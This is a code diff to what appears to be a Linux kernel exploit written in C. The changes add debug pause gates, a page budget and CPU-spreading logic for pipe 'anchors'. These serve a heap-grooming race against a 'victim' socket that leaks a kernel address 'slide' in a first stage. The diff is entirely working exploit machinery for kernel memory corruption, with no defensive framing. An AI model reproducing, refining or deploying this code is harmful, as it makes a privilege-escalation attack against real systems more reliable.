@@ -5377,6 +5377,67 @@ static unsigned int full_close_leak_pipes(struct full_leak_stage *stage)
 	return closed;
 }
 
+/* lhasa100 DBG_* debug gates: env-enabled, default inert. */
+static bool debug_gate_enabled(const char *name)
+{
+	const char *e = getenv(name);
+
+	return e != NULL && e[0] != '\0';
+}
+
+/* lhasa100 LEAK_ANCHOR_PAGE_BUDGET: cap the anchor count so the anchor
+ * pipes stay within the reclaim page budget (480 by default, matching
+ * the upstream ceiling). 0 disables the trim entirely. */
+#define FULL_LEAK_ANCHOR_PAGE_BUDGET 480U
+#define FULL_LEAK_ANCHOR_PAGE_BUDGET_MAX 4096U
+
+static unsigned int full_anchor_page_budget(void)
+{
+	const char *env = getenv("LEAK_ANCHOR_PAGE_BUDGET");
+	unsigned long parsed;
+
+	if (env == NULL || env[0] == '\0')
+		return FULL_LEAK_ANCHOR_PAGE_BUDGET;
+	parsed = strtoul(env, NULL, 0);
+	if (parsed > (unsigned long)FULL_LEAK_ANCHOR_PAGE_BUDGET_MAX)
+		parsed = (unsigned long)FULL_LEAK_ANCHOR_PAGE_BUDGET_MAX;
+	return (unsigned int)parsed;
+}
+
+static bool full_anchor_spread_enabled(void)
+{
+	const char *e = getenv("LEAK_ANCHOR_SPREAD");
+
+	if (e == NULL || e[0] == '\0')
+		return false;
+	return strtoul(e, NULL, 0) != 0UL;
+}
+
+/* Fill cpus[] with the decoy-allowed (or affinity) CPU set used to spread
+ * anchor pipes across CPUs; returns the count. */
+static unsigned int full_anchor_spread_cpus(int *cpus, unsigned int max)
+{
+	int c;
+	unsigned int n = 0;
+
+	if (g_decoy_allowed_cpus_valid) {
+		for (c = 0; c < CPU_SETSIZE && n < max; c++)
+			if (CPU_ISSET(c, &g_decoy_allowed_cpus))
+				cpus[n++] = c;
+	}
+	if (n == 0) {
+		cpu_set_t allowed;
+
+		CPU_ZERO(&allowed);
+		if (sched_getaffinity(0, sizeof(allowed), &allowed) == 0) {
+			for (c = 0; c < CPU_SETSIZE && n < max; c++)
+				if (CPU_ISSET(c, &allowed))
+					cpus[n++] = c;
+		}
+	}
+	return n;
+}
+
 static bool full_anchor_gate_enabled(void)
 {
 	const char *env = getenv("LEAK_ANCHOR_PIPES");
@@ -5412,19 +5473,41 @@ static unsigned int full_anchor_wanted_count(void)
  * purged. The FD budget caps the count. Returns the number created; the
  * caller abandons the victim when fewer than FULL_LEAK_ANCHOR_MIN_COUNT
  * anchors survive. */
-static unsigned int full_create_leak_anchors(struct full_leak_stage *stage)
+static unsigned int full_create_leak_anchors(struct full_leak_stage *stage,
+					     int q_cpu)
 {
 	unsigned int wanted = full_anchor_wanted_count();
 	unsigned int budget;
 	unsigned int made = 0;
 	unsigned int i;
 	int last_error = 0;
+	bool spread = full_anchor_spread_enabled();
+	int spread_cpus[DECOY_MAX_CPUS];
+	unsigned int nspread = 0;
+	int orig_cpu = -1;
 
 	budget = pipe_budget_from_rlimit();
 	if (budget < wanted) {
 		fprintf(stderr, "LEAK_ANCHOR_BUDGET want=%u budget=%u room=%u\n",
 			wanted, budget, budget);
 		wanted = budget;
+	}
+	{
+		unsigned int page_budget = full_anchor_page_budget();
+		unsigned int page_room;
+
+		if (page_budget != 0U) {
+			if (stage->pipes_made >= page_budget)
+				page_room = 0U;
+			else
+				page_room = page_budget - stage->pipes_made;
+			if (wanted > page_room) {
+				fprintf(stderr,
+					"LEAK_ANCHOR_PAGE_BUDGET want=%u pipes=%u page_room=%u\n",
+					wanted, stage->pipes_made, page_room);
+				wanted = page_room;
+			}
+		}
 	}
 	stage->anchors_wanted = wanted;
 	if (wanted == 0U)
@@ -5436,15 +5519,29 @@ static unsigned int full_create_leak_anchors(struct full_leak_stage *stage)
 			wanted, errno, sched_getcpu());
 		return 0U;
 	}
+	if (spread)
+		nspread = full_anchor_spread_cpus(spread_cpus, DECOY_MAX_CPUS);
+	orig_cpu = sched_getcpu();
 	for (i = 0; i < wanted; i++) {
 		int capacity;
 		int resized;
 		bool failed = false;
+		int cpu = -1;
 
+		if (spread && nspread > 0) {
+			cpu = spread_cpus[i % nspread];
+			(void)pin_current_thread(cpu);
+		}
 		stage->anchors[i][0] = -1;
 		stage->anchors[i][1] = -1;
 		if (pipe2(stage->anchors[i], O_CLOEXEC) != 0) {
 			last_error = errno;
+			if (spread && cpu >= 0) {
+				fprintf(stderr,
+					"LEAK_ANCHOR_SPREAD_SKIP cpu=%d errno=%d\n",
+					cpu, last_error);
+				continue;
+			}
 			break;
 		}
 		capacity = fcntl(stage->anchors[i][1], F_GETPIPE_SZ);
@@ -5470,6 +5567,12 @@ static unsigned int full_create_leak_anchors(struct full_leak_stage *stage)
 				(void)close(stage->anchors[i][1]);
 			stage->anchors[i][0] = -1;
 			stage->anchors[i][1] = -1;
+			if (spread && cpu >= 0) {
+				fprintf(stderr,
+					"LEAK_ANCHOR_SPREAD_SKIP cpu=%d errno=%d\n",
+					cpu, last_error);
+				continue;
+			}
 			break;
 		}
 		made++;
@@ -5478,6 +5581,12 @@ static unsigned int full_create_leak_anchors(struct full_leak_stage *stage)
 	fprintf(stderr,
 		"LEAK_ANCHOR alloc=%u/%u size=%u errno=%d cpu=%d\n",
 		made, wanted, FULL_LEAK_ANCHOR_SIZE, last_error, sched_getcpu());
+	if (spread && nspread > 0)
+		fprintf(stderr,
+			"LEAK_ANCHOR_SPREAD want=%u made=%u other_cpus=%u q_cpu=%d\n",
+			wanted, made, nspread, q_cpu);
+	if (spread && orig_cpu >= 0)
+		(void)pin_current_thread(orig_cpu);
 	if (made == 0U) {
 		free(stage->anchors);
 		stage->anchors = NULL;
@@ -6380,7 +6489,7 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 	 * victim without the dangerous purge; the caller retries the next
 	 * stage. */
 	if (full_anchor_gate_enabled()) {
-		unsigned int anchor_made = full_create_leak_anchors(stage);
+		unsigned int anchor_made = full_create_leak_anchors(stage, q_cpu);
 
 		if (anchor_made < FULL_LEAK_ANCHOR_MIN_COUNT) {
 			fprintf(stderr,
@@ -6484,6 +6593,12 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 			pause_retain("verify_required");
 		}
 	}
+	if (debug_gate_enabled("DBG_PARK_BEFORE_PURGE")) {
+		fprintf(stderr, "DBG_PARK_BEFORE_PURGE stage=%u attempt=%u\n",
+			stage_index, stage->race.attempt);
+		fflush(stderr);
+		pause_retain("dbg_before_purge");
+	}
 	if (connect(stage->race.victim_fd, &unspecified,
 		    sizeof(unspecified)) != 0)
 		distinct_quarantine("leak natural stale purge failed", false);
@@ -6505,6 +6620,12 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 		"LEAKAUX_PURGE aux_freed=%d before_ok=%d after_ok=%d\n",
 		aux_skb_freed ? 1 : 0, aux_before_ok ? 1 : 0,
 		aux_after_ok ? 1 : 0);
+	if (debug_gate_enabled("DBG_PARK_AFTER_PURGE")) {
+		fprintf(stderr, "DBG_PARK_AFTER_PURGE stage=%u attempt=%u\n",
+			stage_index, stage->race.attempt);
+		fflush(stderr);
+		pause_retain("dbg_purge");
+	}
 	fd_budget = pipe_budget_from_rlimit();
 	if (fd_budget < FULL_LEAK_PIPE_COUNT)
 		distinct_quarantine("leak pipe fd budget insufficient", false);
@@ -6641,14 +6762,32 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 		if (!quiet)
 			pause_retain("leak_tx_not_quiet");
 	}
-	error_number = detach_filter(stage->aux.rx);
-	if (error_number != 0)
-		distinct_quarantine("leak filter detach failed", false);
+	if (debug_gate_enabled("DBG_SKIP_DETACH")) {
+		fprintf(stderr, "DBG_SKIP_DETACH waitq_begin stage=%u\n",
+			stage_index);
+		fflush(stderr);
+	} else {
+		error_number = detach_filter(stage->aux.rx);
+		if (error_number != 0)
+			distinct_quarantine("leak filter detach failed", false);
+	}
+	if (debug_gate_enabled("DBG_PARK_AFTER_DETACH")) {
+		fprintf(stderr, "DBG_PARK_AFTER_DETACH stage=%u attempt=%u\n",
+			stage_index, stage->race.attempt);
+		fflush(stderr);
+		pause_retain("dbg_detach");
+	}
 	error_number = wait_for_queued_bytes(
 		stage->aux.rx, (int)(FULL_LEAK_LOST_SIZE + FULL_LEAK_AUX_B_SIZE),
 		deadline_after_ms(RETRANSMIT_TIMEOUT_MS), &queued);
 	if (error_number != 0)
 		distinct_quarantine("leak retransmit failed", false);
+	if (debug_gate_enabled("DBG_PARK_AFTER_WAITQ")) {
+		fprintf(stderr, "DBG_PARK_AFTER_WAITQ stage=%u attempt=%u\n",
+			stage_index, stage->race.attempt);
+		fflush(stderr);
+		pause_retain("dbg_waitq");
+	}
 	error_number = set_integer_option(stage->aux.rx, IPPROTO_IP,
 					  IP_MINTTL, 200);
 	if (error_number != 0)
@@ -6688,6 +6827,7 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 
 	stage->pipes_resized = full_resize_leak_pipes(stage->pipes,
 						      stage->pipes_made);
+	fprintf(stderr, "LEAKMARK pipes_resized=%u\n", stage->pipes_resized);
 	if (stage->pipes_resized < FULL_LEAK_MIN_RESIZED_PIPES) {
 		fprintf(stderr,
 			"LEAK_PIPES insufficient resized=%u min=%u\n",
@@ -6748,6 +6888,16 @@ static bool full_run_leak_stage(struct full_leak_stage *stage,
 	 * its 12288 messages frees ~1500 order-3 cg-4k slabs plus AF_UNIX
 	 * skbs on q_cpu and destabilizes the PCP lists Stage B relies on.
 	 * release_safe_pools() frees it at exit/pause. */
+	if (debug_gate_enabled("DBG_EXIT_AFTER_STAGEA")) {
+		fprintf(stderr, "DBG_STAGEA_OK slide=0x%llx\n",
+			(unsigned long long)*validated_slide);
+		fflush(stderr);
+		pause_retain("stagea_exit");
+	} else if (debug_gate_enabled("DBG_STAGEA_OK")) {
+		fprintf(stderr, "DBG_STAGEA_OK slide=0x%llx\n",
+			(unsigned long long)*validated_slide);
+		fflush(stderr);
+	}
 	stage->candidate_valid = true;
 	return true;
 }
